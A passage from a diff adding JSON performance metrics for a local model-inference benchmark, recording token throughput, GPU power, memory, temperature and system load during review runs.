+  "prompt_tokens": 21472,
+  "completion_tokens": 512,
+  "prefill_tok_s": 1813.1,
+  "decode_tok_s": 68.8,
+  "finish": "length",
+  "reasoning_chars": 1562
+ },
+ "gpu_reviews": {
+  "seconds": 2308.3,
+  "peak_vram_mib": 20052.0,
+  "avg_power_w": 144.9,
+  "max_power_w": 147.086,
+  "energy_j": 331555,
+  "avg_gpu_util": 89.5,
+  "max_temp_c": 83.0,
+  "power_capped_s": 38.1
+ },
+ "two_parallel": {
+  "wall_seconds": 52.1,
+  "tok_s_total": 69.1
+ },
+ "gpu_run": {
+  "seconds": 2383.4,
+  "peak_vram_mib": 20052.0,
+  "avg_power_w": 144.7,
+  "max_power_w": 147.086,
+  "energy_j": 342046,
+  "avg_gpu_util": 89.4,
+  "max_temp_c": 83.0,
+  "power_capped_s": 48.6
+ },
+ "machine_after": {
+  "loadavg": [
+   "4.08",
+   "3.89",
+   "4.96"
+  ],
+  "mem_available_gb": 31.7,
+  "swap_used_gb": 17.2
+ },
+ "median_review_seconds": 123.16499999999999
+}
